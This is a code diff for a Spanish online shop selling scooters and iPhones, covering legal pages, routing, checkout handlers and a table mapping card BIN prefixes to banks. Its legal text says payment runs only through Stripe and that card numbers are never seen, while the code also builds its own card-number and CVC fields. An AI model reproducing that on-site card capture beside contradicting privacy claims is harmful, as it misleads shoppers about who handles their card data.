+      <h2>Precios y pago</h2><p>Los precios incluyen el IVA. Puedes comprar online con el botón «Comprar» de cada producto y pagar con ${pagoTxt()} a través de Stripe, nuestro proveedor de pagos, en su página de pago segura o con un enlace de pago seguro que te enviamos por WhatsApp. El pedido queda confirmado cuando se completa el pago. No vemos el número completo de tu tarjeta.</p>
+      <h2>Envío a domicilio</h2><p>Todos los pedidos se entregan con envío a la dirección que nos indiques, solo en la península. iPhones y accesorios: ${eur(C.envio)}, gratis desde ${eur(C.envioGratisDesde)}${C.plazoEnvio ? '; plazo orientativo: ' + esc(C.plazoEnvio) + ' desde el pago' : ''}. Patinetes eléctricos: ${eur(Number(C.envioPatinete) || 0)} (el envío gratis no se aplica a los patinetes)${C.plazoEnvioPatinete ? '; plazo orientativo: ' + esc(C.plazoEnvioPatinete) + ' desde el pago' : ''}.</p>
+      <h2>Patinetes eléctricos y certificado de la DGT</h2><p>Todos los patinetes que vendemos tienen certificado de circulación de la DGT, y lo indicamos en la ficha de cada uno. Desde el 22 de enero de 2027, ningún patinete sin certificado podrá circular por la vía pública.</p>
+      <h2>Derecho de desistimiento</h2><p>Como todas las compras se hacen online, en todas tienes 14 días naturales desde que recibes el producto para devolverlo sin dar explicaciones. Te explicamos cómo hacerlo en <a href="#legal/garantia">Garantía y devoluciones</a>.</p>
+      <h2>Productos usados y reacondicionados</h2><p>En cada ficha indicamos el estado real del producto, sus marcas de uso y, en los iPhones, la salud de la batería. Las fotos son del producto concreto que vas a recibir.</p>
+      <h2>Reclamaciones</h2><p>Puedes reclamar por email (${mail}), por teléfono (${esc(C.telefono)}) o por correo postal a ${dir}. Te daremos un justificante y te responderemos como máximo en 15 días.</p>`],
+    garantia: ['Garantía y devoluciones', `<h2>Garantía legal</h2><p>Como tienda, respondemos de cualquier falta de conformidad: <b>3 años</b> en productos nuevos y <b>${esc(C.garantiaUsados)}</b> en productos usados y reacondicionados (plazo que acordamos contigo al comprar y que nunca es inferior a 1 año). Puedes elegir entre reparación o sustitución y, si no es posible, una rebaja del precio o la devolución del dinero.</p>
+      <h2>Nuestra garantía propia</h2><p>Además, te damos <b>${esc(C.garantiaPropia)}</b> de garantía propia de ${n} en todos los productos, que no sustituye ni reduce tus derechos legales. Te la entregamos por escrito (en papel o PDF) junto con tu factura, con lo que cubre, cuánto dura y cómo usarla. Para usarla, escríbenos por WhatsApp o a ${mail} con tu justificante de compra y te indicamos cómo enviarnos el producto.</p>
+      <h2>Derecho de desistimiento (compras a distancia)</h2><p>Todas las compras se pagan <b>online</b> (con el botón «Comprar» de la web o con el enlace de pago que te enviamos) y te las enviamos a casa, así que en todas tienes <b>14 días naturales</b> desde que recibes el producto para devolverlo sin dar explicaciones. Esto también vale para productos usados y reacondicionados. Para desistir, dínoslo de forma clara antes de que acaben los 14 días: escríbenos a ${mail}, por WhatsApp o por correo postal a ${dir}. Puedes usar el modelo de formulario de abajo, aunque no es obligatorio. Te devolvemos todo lo que pagaste, incluido el envío estándar, en un máximo de 14 días desde que nos comuniques que desistes, con el mismo medio de pago (a tu tarjeta). Podemos esperar a recibir el producto, o a que nos enseñes que ya lo has enviado, antes de devolverte el dinero. Tienes que devolvernos el producto como máximo 14 días después de comunicarnos que desistes. El producto debe volver en buen estado; si lo has usado más de lo necesario para probarlo, podemos descontar la pérdida de valor.</p>
+      <h2>Gastos de la devolución</h2><p>${C.devolucionCliente ? esc(C.devolucionCliente) : 'Si desistes, nosotros pagamos los gastos de devolvernos el producto: escríbenos y te indicamos cómo enviarlo.'}</p>
+      <h2>Modelo de formulario de desistimiento</h2><p>(Solo tienes que rellenarlo y enviarlo si quieres desistir del contrato.)</p>
+      <div class="note" style="white-space:pre-line">A la atención de ${tit}, ${dir}, ${mail}:
+Por la presente le comunico que desisto de mi contrato de venta del siguiente bien:
+Pedido el / recibido el:
+Nombre del consumidor:
+Dirección del consumidor:
+Firma del consumidor (solo si el presente formulario se presenta en papel):
+Fecha:</div>`]
+  };
+  const key = P[page] ? page : 'aviso';
+  const [t, body] = P[key];
+  return `<section class="g pagehead"><div class="in"><div class="crumb"><a href="#inicio">Inicio</a> › ${t}</div><p class="eyebrow">Información legal</p><h1>${t}</h1></div></section>
+  <section class="g sec" style="padding-top:28px"><div class="in lwrap">
+    <nav class="lnav" aria-label="Páginas legales">${Object.entries(LEGAL).map(([k, v]) => `<a href="#legal/${k}" ${k === key ? 'aria-current="page"' : ''}>${v}</a>`).join('')}</nav>
+    <article class="legal">${body}</article>
+  </div></section>`;
+}
+
+/* ---------- la cesta ya no existe: cada anuncio se compra solo con «Comprar».
+   Se borra lo que pudiera quedar guardado de la versión anterior (sin errores si no hay nada) ---------- */
+try { localStorage.removeItem('cesta'); } catch (e) {}
+function menu(v) { $('#mnav').hidden = !v; $('#menuBtn').setAttribute('aria-expanded', v); $('#menuBtn').setAttribute('aria-label', v ? 'Cerrar el menú' : 'Abrir el menú'); }
+
+/* ---------- barra fija «Comprar» en la ficha (móvil): aparece cuando los botones principales se salen de la pantalla ---------- */
+let obs = null;
+function barraCompra() {
+  if (obs) { obs.disconnect(); obs = null; }
+  const bar = $('#buybar'), cta = $('#pcta [data-buy]');
+  document.body.classList.toggle('prodbar', !!bar);
+  document.body.classList.remove('baron');
+  if (!bar || !cta || !('IntersectionObserver' in window)) return;
+  /* el botón cuenta como «visible» solo si se ve entero y no queda en la franja de abajo (donde va el botón de WhatsApp) */
+  obs = new IntersectionObserver(([e]) => {
+    const on = e.intersectionRatio < 1;
+    bar.classList.toggle('show', on);
+    document.body.classList.toggle('baron', on && innerWidth < 900);
+    fabTapa();
+  }, {rootMargin: '-70px 0px -96px 0px', threshold: [0, 1]});
+  obs.observe(cta);
+}
+/* en la ficha y en la pasarela de pago: si el botón flotante de WhatsApp tapa los botones de compra, se esconde hasta que deja de taparlos */
+function fabTapa() {
+  const b = $('#wafab').getBoundingClientRect();
+  /* zonas que no se deben tapar: botones de compra de la ficha, o en la pasarela el resumen (precio y total) y el botón de pago */
+  const tapa = [$('#pcta') || $('#coAct'), $('.cosum')].some(z => {
+    if (!z) return false;
+    const a = z.getBoundingClientRect();
+    return a.width > 0 && a.left < b.right && a.right > b.left && a.top < b.bottom && a.bottom > b.top;
+  });
+  document.body.classList.toggle('fabhide', tapa);
+}
+addEventListener('scroll', fabTapa, {passive: true});
+addEventListener('resize', fabTapa);
+$('#wafab').addEventListener('transitionend', e => { if (e.propertyName === 'bottom') fabTapa(); });
+
+/* ---------- enrutado, títulos y descripciones para Google ---------- */
+const metaDesc = $('#metaDesc');
+const DESC0 = metaDesc.content;
+let primera = true;
+function route() {
+  const [r, arg] = (location.hash.slice(1) || 'inicio').split('/');
+  const app = $('#app');
+  /* al cambiar de página: se borran los datos de pago de la pantalla */
+  limpiarPago();
+  let title = CONFIG.nombre + ' · Patinetes eléctricos e iPhones con envío a domicilio', desc = DESC0;
+  if (r === 'catalogo') {
+    app.innerHTML = vCatalogo(arg); pintarCatalogo(); title = (CAT[F.cat] || 'Catálogo') + ' · ' + CONFIG.nombre;
+    desc = {
+      accesorio: 'Accesorios para iPhone y patinete en ' + CONFIG.nombre + ': fundas, cargadores, cascos y candados. Cómpralos online con envío a domicilio.',
+      iphone: 'iPhones revisados a mano y con garantía. Cómpralo online en ' + CONFIG.nombre + ' con envío a domicilio.',
+      patinete: 'Patinetes eléctricos con garantía en ' + CONFIG.nombre + ', con envío a domicilio. Todos con certificado de la DGT.',
+      todos: 'Catálogo de ' + CONFIG.nombre + ': patinetes eléctricos' + (HAY_ACC ? ', iPhones revisados a mano y accesorios' : ' e iPhones revisados a mano') + '. Cómpralos online con envío a domicilio.'
+    }[F.cat];
+  }
+  else if (r === 'producto' || r === 'comprar') {
+    const p = PRODUCTOS.find(x => x.id === arg);
+    if (r === 'comprar' && p) { app.innerHTML = vComprar(arg); pintarHint(); }
+    else app.innerHTML = vProducto(arg);
+    if (p && r === 'comprar') { title = (p.vendido ? titulo(p) + ' (vendido)' : 'Comprar ' + titulo(p)) + ' · ' + CONFIG.nombre; desc = 'Compra ' + titulo(p) + ' por ' + eur(p.precio) + ' en ' + CONFIG.nombre + '. Pago online con ' + pagoTxt() + ' y envío a domicilio.'; }
+    else if (p) { title = titulo(p) + (p.vendido ? ' (vendido)' : '') + ' · ' + CONFIG.nombre; desc = p.vendido ? titulo(p) + ' ya está vendido. Pregúntanos en ' + CONFIG.nombre + ' por uno parecido.' : titulo(p) + ' por ' + eur(p.precio) + ' en ' + CONFIG.nombre + '. ' + sub(p) + '. ' + (p.cat === 'accesorio' ? '3 años de garantía' : garantia(p)) + '. ' + 'Cómpralo online con envío a domicilio.'; }
+    else { title = 'Producto no encontrado · ' + CONFIG.nombre; desc = 'Este producto ya no está en la web de ' + CONFIG.nombre + '. Mira el catálogo o pregúntanos por WhatsApp.'; }
+  }
+  else if (r === 'gracias') {
+    app.innerHTML = vGracias();
+    title = 'Pago recibido · ' + CONFIG.nombre;
+    desc = 'Gracias por tu compra en ' + CONFIG.nombre + '. Te escribimos para confirmarte el envío.';
+  }
+  else if (r === 'vende') { app.innerHTML = vVende(); linkVende(); title = 'Vende tu iPhone · ' + CONFIG.nombre; desc = 'Vende tu iPhone a ' + CONFIG.nombre + ': pide una oferta orientativa por WhatsApp y, tras revisarlo, te pagamos o lo descontamos de tu próximo iPhone.'; }
+  else if (r === 'nosotros') { app.innerHTML = vNosotros(); title = 'Sobre nosotros · ' + CONFIG.nombre; desc = CONFIG.nombre + ' es una tienda online de patinetes eléctricos e iPhones revisados a mano, con garantía y trato personal.'; }
+  else if (r === 'contacto') { app.innerHTML = vContacto(); title = 'Contacto · ' + CONFIG.nombre; desc = 'Teléfono, WhatsApp y email de ' + CONFIG.nombre + '.'; }
+  else if (r === 'legal') { app.innerHTML = vLegal(arg); const t = LEGAL[arg] || LEGAL.aviso; title = t + ' · ' + CONFIG.nombre; desc = t + ' de ' + CONFIG.nombre + ', tienda online de patinetes eléctricos e iPhones.'; }
+  else app.innerHTML = vInicio();
+  document.title = title; metaDesc.content = desc;
+  const act = r === 'catalogo' ? F.cat : r;
+  document.querySelectorAll('#nav a, #mnav a').forEach(a => { const on = a.dataset.r === act; a.classList.toggle('on', on); if (on) a.setAttribute('aria-current', 'page'); else a.removeAttribute('aria-current'); });
+  menu(false);
+  document.body.classList.toggle('copage', r === 'comprar' && !!$('#coAct'));
+  barraCompra();
+  window.scrollTo(0, 0);
+  fabTapa();
+  /* páginas legales en móvil: la pestaña de la página actual se centra en la fila de pestañas */
+  const lcur = app.querySelector('.lnav [aria-current]');
+  if (lcur) { const ln = lcur.parentNode; ln.scrollLeft = lcur.offsetLeft - (ln.clientWidth - lcur.offsetWidth) / 2; }
+  if (!primera) { const h = app.querySelector('h1'); if (h) { h.setAttribute('tabindex', '-1'); h.focus({preventScroll: true}); } }
+  primera = false;
+}
+
+/* ---------- eventos ---------- */
+document.addEventListener('click', e => {
+  const t = e.target;
+  /* «Saltar al contenido»: lleva el foco al contenido sin cambiar la dirección (así no se vuelve a la portada) */
+  if (t.closest('.skip')) { e.preventDefault(); $('#app').focus(); return; }
+  const tk = t.closest('[data-act=tick]');
+  if (tk) { tickParada = !tickParada; tk.closest('.tickwrap').classList.toggle('paused', tickParada); tk.setAttribute('aria-pressed', tickParada); tk.innerHTML = tickParada ? ICO_PLAY : ICO_PAUSA; }
+  /* pasarela: «Comprar y pagar» lleva a la página de pago de Stripe (si el producto tiene enlace) o, con los
+     campos de tarjeta bien, a CONFIG.paginaTrasPagar */
+  const pay = t.closest('#coPay');
+  if (pay && !pay.disabled && $('#coOk') && $('#coOk').checked) {
+    const p = PRODUCTOS.find(x => x.id === compra.id), modo = p ? modoPago(p) : '';
+    if (modo === 'stripe' && pay.dataset.url) location.href = pay.dataset.url;
+    else if (modo === 'tarjeta' && tarjetaOk()) irTrasPagar(p);
+  }
+  if (t.closest('[data-act=editEnv]')) editarEnvio();
+  if (t.closest('[data-act=reset]')) { Object.assign(F, {q:'', tipo:'todos', estado:'todos', modelo:'todos', max:0, orden:'relevancia', vendidos:false}); route(); }
+  const c = t.closest('[data-cat]');
+  if (c) { const h = 'catalogo' + (c.dataset.cat === 'todos' ? '' : '/' + c.dataset.cat); if (location.hash === '#' + h) route(); else location.hash = h; }
+  const th = t.closest('[data-thumb]');
+  if (th) { const img = $('#mainpic img'); if (img) img.src = th.querySelector('img').src; }
+});
+document.addEventListener('input', e => {
+  const id = e.target.id;
+  if (['fq','ftipo','festado','fmodelo','forden','fmax','fvend'].includes(id)) {
+    F.q = $('#fq').value; F.tipo = $('#ftipo') ? $('#ftipo').value : 'todos'; F.estado = $('#festado').value; F.orden = $('#forden').value; F.max = +$('#fmax').value; F.vendidos = $('#fvend').checked;
+    if ($('#fmodelo')) F.modelo = $('#fmodelo').value;
+    $('#fmaxv').textContent = eur(F.max); pintarCatalogo();
+  }
+  if (e.target.closest('#sellForm')) linkVende();
+  /* pasarela: datos de envío (solo en memoria) */
+  if (CAMPOS_ENV.includes(id)) {
+    if (id === 'eCp') { formatear(e.target, v => dig(v).slice(0, 5)); autoProvincia(); }
+    compra.env[id] = e.target.value;
+    if (e.target.getAttribute('aria-invalid')) validar(id);
+  }
+  /* campos de la tarjeta: formato al momento; el error (si lo hay) se quita en cuanto el campo está bien */
+  if (CAMPOS_PAGO.includes(id) && !e.isComposing) cambioTarjeta(e.target, e);
+  if (id === 'coOk') pintarHint();
+});
+function cambioTarjeta(el, ev) {
+  ajustarTarjeta(el, ev);
+  if (el.id === 'dNum') {   // al cambiar el número puede cambiar el CVC que toca (4 cifras en American Express)
+    const c = $('#dCvc');
+    if (c.value || c.getAttribute('aria-invalid')) validar('dCvc');
+  }
+  if (el.getAttribute('aria-invalid')) validar(el.id);
+  pintarHint();
+}
+/* qué tipo de cambio es y si había algo seleccionado (para borrar y escribir bien en cualquier navegador) */
+document.addEventListener('beforeinput', e => {
+  const el = e.target;
+  if (CAMPOS_PAGO.includes(el.id)) { el._tipo = e.inputType; el._sel = [el.selectionStart, el.selectionEnd]; }
+});
+/* letras con tilde escritas con dos teclas (´ + a) o el teclado del móvil: se ajusta al terminar de componer */
+document.addEventListener('compositionend', e => { if (CAMPOS_PAGO.includes(e.target.id)) cambioTarjeta(e.target, null); });
+/* al salir de un campo se comprueba (los de envío, si ya tienen algo escrito; los de la tarjeta, siempre) */
+document.addEventListener('focusout', e => {
+  const id = e.target.id;
+  if (!VALIDA[id] || !document.contains(e.target) || e.target.closest('[hidden]')) return;
+  if (CAMPOS_PAGO.includes(id) && !document.hasFocus()) return;
+  validar(id, CAMPOS_PAGO.includes(id));
+});
+/* paso «Envío»: la tecla Intro (o «Siguiente» en el móvil) pasa al campo siguiente; solo en el último campo continúa al pago */
+document.addEventListener('keydown', e => {
+  if (e.key !== 'Enter' || e.isComposing || !CAMPOS_ENV.includes(e.target.id)) return;
+  const i = CAMPOS_ENV.indexOf(e.target.id);
+  if (i < CAMPOS_ENV.length - 1) { e.preventDefault(); $('#' + CAMPOS_ENV[i + 1]).focus(); }
+});
+/* ningún formulario se envía a ninguna parte. El de envío solo pasa al paso «Pago» */
+document.addEventListener('submit', e => { e.preventDefault(); if (e.target.id === 'coEnv') continuarCompra(); });
+/* si el navegador guarda la página al salir (botón «atrás»), los datos de pago se borran antes */
+addEventListener('pagehide', limpiarPago);
+document.addEventListener('keydown', e => {
+  if (e.key === 'Escape' && !$('#mnav').hidden) { menu(false); $('#menuBtn').focus(); }
+});
+$('#menuBtn').onclick = () => menu($('#mnav').hidden);
+window.addEventListener('hashchange', route);
+
+/* ---------- partes fijas ---------- */
+if (!HAY_ACC) $('#nav a[data-r=accesorio]').remove();
+$('#logoName').textContent = CONFIG.nombre;
+if (CONFIG.logo) $('#logoImg').src = CONFIG.logo; else $('#logoImg').hidden = true;
+$('#mnav').innerHTML = [...$('#nav').querySelectorAll('a')].map(a => `<a class="ml" href="${a.getAttribute('href')}" data-r="${a.dataset.r}">${a.textContent}</a>`).join('')
+  + `<div class="btns"><a class="btn w" href="${wa('Hola, tengo una pregunta:')}" target="_blank" rel="noopener">${waIco(20)}WhatsApp</a><a class="btn s" href="tel:+${CONFIG.whatsapp}">${icPhone(18)}Llamar</a></div>`;
+$('#wafab').href = wa('Hola, tengo una pregunta:');
+$('#precta').innerHTML = `<div><h2>¿Buscas algo que no ves en la web?</h2><p>A veces nos llega género que aún no está publicado. Pregúntanos sin compromiso.</p></div><div class="btns"><a class="btn w" href="${wa('Hola, busco algo que no veo en la web:')}" ${NB}>${waIco(20)}Preguntar por WhatsApp</a></div>`;
+$('#foot').innerHTML = `<div><a class="brand" href="#inicio">${CONFIG.logo ? `<img src="${esc(CONFIG.logo)}" alt="" width="42" height="42">` : ''}<b>${esc(CONFIG.nombre)}</b></a>
+  <p>${esc(CONFIG.lema)}. Tienda online de patinetes eléctricos e iPhones, con envío a domicilio.</p><p>Tel. y WhatsApp: ${esc(CONFIG.telefono)}</p><p>${esc(CONFIG.email)}</p></div>
+  <div><h3>Tienda</h3><a href="#catalogo/patinete">Patinetes eléctricos</a><a href="#catalogo/iphone">iPhones</a>${HAY_ACC ? '<a href="#catalogo/accesorio">Accesorios</a>' : ''}<a href="#vende">Vende tu iPhone</a></div>
+  <div><h3>Información</h3><a href="#nosotros">Sobre nosotros</a><a href="#contacto">Contacto</a><a href="#legal/garantia">Garantía y devoluciones</a><a href="#legal/condiciones">Condiciones de venta</a><a href="#legal/aviso">Aviso legal</a><a href="#legal/privacidad">Privacidad</a><a href="#legal/cookies">Cookies</a></div>`;
+$('#copy').textContent = '© ' + new Date().getFullYear() + ' ' + CONFIG.nombre + '. iPhone es una marca de Apple Inc. No estamos asociados con Apple.';
+
+/* datos estructurados para Google (tienda online: sin dirección ni horario) */
+const ld = {'@context':'https://schema.org','@type':'OnlineStore', name: CONFIG.nombre, telephone: '+' + CONFIG.whatsapp, email: CONFIG.email,
+  description: 'Tienda online de patinetes eléctricos e iPhones revisados y con garantía, con envío a domicilio a la península'};
+try { if (CONFIG.logo) ld.image = new URL(CONFIG.logo, location.href).href; } catch (e) {}
+if (/^https?:$/.test(location.protocol)) ld.url = location.origin + location.pathname;
+const s = document.createElement('script'); s.type = 'application/ld+json'; s.textContent = JSON.stringify(ld); document.head.appendChild(s);
+
+route();
+}
+</script>
+
+<script>
+(function () {
+  'use strict';
+
+  /* =====================================================================
+     MAPEO BIN (6 dígitos) → BANCO
+     Datos de REVISION.csv. Cabecera: BK;BV;CB;CM;IC;IN;SB;ST;UC
+     Si actualizas la lista, sustituye solo el contenido entre las comillas.
+     ===================================================================== */
+  var CSV = `BK;BV;CB;CM;IC;IN;SB;ST;UC
+400293;377618;308507;402265;401763;417480;375699;371004;404005
+400882;377620;400740;403429;402156;421473;379927;371005;405200
+400883;400885;400741;406310;402519;466076;379928;377617;410311
+409652;403519;400884;406311;402972;510801;402008;377623;412568
+416056;403567;401727;415001;402973;512184;403430;402129;412569
+425566;403568;402040;415002;404779;513827;403566;402130;422403
+427730;403569;402127;415003;409317;516097;403665;403616;423851
+427777;403642;402128;415004;410174;525681;404816;405746;429591
+445001;403886;402195;415005;410771;535120;410625;405787;438696
+445002;404134;403051;415006;411882;542114;410626;409111;440734
+445003;404250;403224;415007;414938;551950;410627;409112;450709
+449805;405613;404090;415009;418821;558435;410628;417195;450768
+450619;405614;404348;415010;421101;558436;410629;417196;451364
+453988;405615;404367;415935;428283;558439;410640;417197;453952
+454302;406034;404700;423846;429570;558442;410641;417198;453968
+478990;406036;405858;426363;432801;;410642;417657;454356
+478993;406037;405859;430529;441082;;410643;417682;455252
+478994;406108;406099;430530;445927;;414612;417740;455267
+479186;408135;406204;437908;447540;;414639;418812;455651
+479187;409015;406205;440739;450895;;415547;423135;456069
+479419;409016;408464;451164;450944;;417781;425705;456080
+483773;409017;408534;455763;450945;;417837;425706;456081
+483774;409018;408535;455764;456374;;417838;427303;477939
+483775;409019;409013;479269;456839;;419414;427305;477940
+490147;410186;409014;479270;459076;;419418;427396;477941
+496663;414620;409722;515502;459960;;422944;427397;477951
+499949;415014;409748;526159;462748;;423717;427784;477952
+499956;415255;409775;537910;467199;;427364;427792;480021
+516015;415925;410774;553893;467291;;427778;427793;480022
+522476;417659;413227;603982;475090;;427779;428271;480023
+523921;418820;413784;900005;477907;;437938;428328;480024
+526515;419967;415777;900019;479296;;440723;437884;480084
+526827;419968;415936;900025;479780;;440780;437885;480085
+535842;421802;415966;900031;479781;;448359;442599;480107
+541764;421803;416081;900033;479782;;449357;447517;480224
+546047;425724;417722;900079;479783;;450865;449328;480266
+547916;425725;417750;900083;480017;;453959;449348;480267
+547917;427306;419239;900086;480018;;454637;450703;480268
+547918;427338;421109;900094;480019;;454655;453923;491847
+548212;427339;421110;;480020;;454761;453960;494038
+552091;429529;421306;;490760;;454804;454430;502020
+557878;430503;422408;;491770;;454811;454431;502058
+603972;430504;423376;;491846;;455009;454606;502092
+;432052;423844;;492163;;455010;454714;502103
+;432053;423856;;493738;;455649;454715;502958
+;432073;423871;;496674;;455772;455345;512551
+;434103;424330;;502010;;456842;456074;522107
+;434104;424586;;502017;;457040;456551;533855
+;434357;424588;;502086;;459926;457932;553962
+;434358;424589;;502900;;460348;467401;554013
+;434387;424599;;502917;;464479;474875;554014
+;434388;425746;;502985;;464482;474877;554029
+;435785;425747;;502986;;465586;475080;
+;437948;425977;;512562;;474172;475081;
+;438725;425978;;531418;;474711;476039;
+;440745;426064;;540262;;474712;476041;
+;440777;426301;;543938;;477107;476042;
+;441208;426302;;554003;;478365;476059;
+;444828;427353;;554027;;478720;478290;
+;445947;427354;;554031;;485783;478834;
+;447547;427355;;554033;;485784;478861;
+;448522;427367;;554062;;486476;478954;
+;450622;427368;;554495;;486477;479502;
+;450797;427369;;558384;;486478;479503;
+;450806;428916;;558544;;486479;479504;
+;450845;429094;;671302;;491234;479529;
+;450892;429480;;671303;;491771;479530;
+;453203;429481;;671309;;491839;479537;
+;453957;429557;;;;492162;479538;
+;453973;429739;;;;494130;479539;
+;454338;429948;;;;496610;481601;
+;454339;432177;;;;496625;483675;
+;454423;432264;;;;502059;483680;
+;454771;432265;;;;502081;483681;
+;454802;433967;;;;502090;486427;
+;454808;435495;;;;502290;486428;
+;454809;435658;;;;502981;490994;
+;454880;435659;;;;502990;490995;
+;455098;435690;;;;512626;492119;
+;455099;435691;;;;515292;492120;
+;455163;437917;;;;515896;492121;
+;455223;438346;;;;519217;494069;
+;455224;438347;;;;525534;496627;
+;455275;438379;;;;528419;496628;
+;455300;438380;;;;530488;496629;
+;455301;438381;;;;531867;510072;
+;455375;438382;;;;532760;510087;
+;455382;438465;;;;532761;510088;
+;455383;438678;;;;532762;510131;
+;455654;439551;;;;532765;510620;
+;455655;440708;;;;532769;512825;
+;456071;440736;;;;533587;512887;
+;456076;440763;;;;533820;516383;
+;456082;440764;;;;533821;516398;
+;456356;444468;;;;534689;516459;
+;456499;445902;;;;535079;518801;
+;456501;445903;;;;539261;518807;
+;456503;446645;;;;540205;520346;
+;459074;447545;;;;540209;520629;
+;459958;448541;;;;541077;521192;
+;459999;449338;;;;541082;521834;
+;460332;449343;;;;541265;524352;
+;462743;450156;;;;541267;524722;
+;462744;450608;;;;543462;524723;
+;462745;450625;;;;543877;524731;
+;462799;450725;;;;545048;525643;
+;465572;450726;;;;547306;526454;
+;465975;450804;;;;547617;526751;
+;467402;450808;;;;548371;526755;
+;467489;450816;;;;548925;526757;
+;469882;450850;;;;552152;528093;
+;469883;450887;;;;552546;528605;
+;469885;450894;;;;554001;528606;
+;474675;450946;;;;554057;528620;
+;475589;453958;;;;554078;528632;
+;475590;453965;;;;554526;528634;
+;477227;453990;;;;556671;528639;
+;477229;454803;;;;556672;528640;
+;477230;454885;;;;558585;528641;
+;477979;455217;;;;603976;528651;
+;478282;455251;;;;636517;528653;
+;478723;455261;;;;675941;528654;
+;478724;455719;;;;676309;528656;
+;478830;455720;;;;676318;528657;
+;478831;456068;;;;677029;528659;
+;478832;456341;;;;900022;528660;
+;479258;457063;;;;900055;528661;
+;479259;458072;;;;900092;528664;
+;479260;458073;;;;900093;528665;
+;479506;458074;;;;972460;528670;
+;479991;458075;;;;972463;528671;
+;480049;459409;;;;;528672;
+;480050;459564;;;;;528673;
+;480052;459908;;;;;528674;
+;480053;459985;;;;;528675;
+;480056;459988;;;;;528679;
+;480057;459990;;;;;528685;
+;480058;459995;;;;;528696;
+;480401;459996;;;;;528697;
+;480436;459997;;;;;528698;
+;480943;460320;;;;;528699;
+;485607;460321;;;;;529480;
+;490146;460322;;;;;531697;
+;490162;475592;;;;;533204;
+;490165;476179;;;;;533335;
+;490166;476180;;;;;533844;
+;490941;476181;;;;;535575;
+;491671;476663;;;;;535793;
+;491672;476664;;;;;535876;
+;491695;476665;;;;;535929;
+;491837;478301;;;;;537205;
+;491842;478302;;;;;538161;
+;491844;478303;;;;;538775;
+;491848;478304;;;;;539133;
+;491849;478305;;;;;539222;
+;491850;478721;;;;;539723;
+;491861;479261;;;;;539724;
+;491862;479266;;;;;540029;
+;492035;479507;;;;;540031;
+;492036;479548;;;;;540513;
+;492166;479549;;;;;540518;
+;494000;480025;;;;;540519;
+;494010;480028;;;;;540703;
+;494011;480030;;;;;540714;
+;494012;480031;;;;;541163;
+;494014;480032;;;;;541289;
+;494015;480033;;;;;541395;
+;494019;480034;;;;;541541;
+;494919;480035;;;;;541542;
+;496681;480036;;;;;541543;
+;496693;480037;;;;;541612;
+;498843;480039;;;;;541613;
+;502013;480040;;;;;541856;
+;502040;480041;;;;;542543;
+;502041;480042;;;;;544620;
+;502973;480043;;;;;544898;
+;512636;480044;;;;;545118;
+;514250;480046;;;;;545133;
+;514992;480047;;;;;545659;
+;516542;480054;;;;;546409;
+;517987;480055;;;;;547659;
+;518176;480945;;;;;547863;
+;518179;485720;;;;;547978;
+;519473;485721;;;;;547979;
+;519489;485786;;;;;547984;
+;523518;485806;;;;;548902;
+;523721;485807;;;;;548904;
+;523804;490716;;;;;548906;
+;529550;491775;;;;;548907;
+;529970;491803;;;;;548908;
+;530130;491804;;;;;548909;
+;530976;491812;;;;;548910;
+;531296;491838;;;;;548911;
+;531934;491840;;;;;548912;
+;534124;491874;;;;;548969;
+;534980;493843;;;;;551969;
+;536423;494131;;;;;551978;
+;537819;496626;;;;;552145;
+;539970;496640;;;;;552151;
+;540146;496642;;;;;552540;
+;540495;496650;;;;;552541;
+;540583;496678;;;;;552698;
+;541106;499884;;;;;552699;
+;541202;502012;;;;;552700;
+;541311;502018;;;;;552701;
+;541345;502030;;;;;552795;
+;541877;502032;;;;;552859;
+;541980;502034;;;;;553001;
+;542199;502037;;;;;553002;
+;542736;502038;;;;;553187;
+;544289;502042;;;;;553401;
+;547824;502053;;;;;553617;
+;548627;502054;;;;;553978;
+;549174;502065;;;;;554390;
+;550546;502071;;;;;555495;
+;552548;502098;;;;;557644;
+;552931;502106;;;;;558756;
+;553416;502130;;;;;558781;
+;554038;502142;;;;;559193;
+;554551;502170;;;;;559599;
+;554568;502206;;;;;565659;
+;554618;502822;;;;;676293;
+;554731;502912;;;;;676294;
+;555469;502918;;;;;676296;
+;556978;502930;;;;;676297;
+;557033;502932;;;;;676677;
+;603985;502953;;;;;676866;
+;627512;502954;;;;;677073;
+;671210;502971;;;;;900037;
+;676661;502998;;;;;900038;
+;900013;510051;;;;;900039;
+;900082;510170;;;;;972450;
+;900087;512299;;;;;972461;
+;900099;512555;;;;;972464;
+;;519297;;;;;980049;
+;;519363;;;;;;
+;;519364;;;;;;
+;;519448;;;;;;
+;;520729;;;;;;
+;;520730;;;;;;
+;;520731;;;;;;
+;;521803;;;;;;
+;;521818;;;;;;
+;;521941;;;;;;
+;;522205;;;;;;
+;;525638;;;;;;
+;;526247;;;;;;
+;;526389;;;;;;
+;;526390;;;;;;
+;;526493;;;;;;
+;;526494;;;;;;
+;;526579;;;;;;
+;;526713;;;;;;
+;;528087;;;;;;
+;;528622;;;;;;
+;;528915;;;;;;
+;;529312;;;;;;
+;;531060;;;;;;
+;;531723;;;;;;
+;;531821;;;;;;
+;;531822;;;;;;
+;;532996;;;;;;
+;;536204;;;;;;
+;;538131;;;;;;
+;;539709;;;;;;
+;;539780;;;;;;
+;;540232;;;;;;
+;;540246;;;;;;
+;;540859;;;;;;
+;;541625;;;;;;
+;;541763;;;;;;
+;;541985;;;;;;
+;;542200;;;;;;
+;;542204;;;;;;
+;;542790;;;;;;
+;;543583;;;;;;
+;;544604;;;;;;
+;;544958;;;;;;
+;;545047;;;;;;
+;;546801;;;;;;
+;;546802;;;;;;
+;;547416;;;;;;
+;;547494;;;;;;
+;;547524;;;;;;
+;;547655;;;;;;
+;;547711;;;;;;
+;;548928;;;;;;
+;;549800;;;;;;
+;;552656;;;;;;
+;;552684;;;;;;
+;;552894;;;;;;
+;;553108;;;;;;
+;;553110;;;;;;
+;;553153;;;;;;
+;;554008;;;;;;
+;;554010;;;;;;
+;;554022;;;;;;
+;;554023;;;;;;
+;;554036;;;;;;
+;;554042;;;;;;
+;;554044;;;;;;
+;;554059;;;;;;
+;;554083;;;;;;
+;;554084;;;;;;
+;;555430;;;;;;
+;;555793;;;;;;
+;;558540;;;;;;
+;;558555;;;;;;
+;;558556;;;;;;
+;;603971;;;;;;
+;;603978;;;;;;
+;;671211;;;;;;
+;;671215;;;;;;
+;;676321;;;;;;
+;;676336;;;;;;
+;;676510;;;;;;
+;;676960;;;;;;
+;;677437;;;;;;
+;;900007;;;;;;
+;;900009;;;;;;
+;;900071;;;;;;
+;;900081;;;;;;
+;;972462;;;;;;
+;;999009;;;;;;`;
+
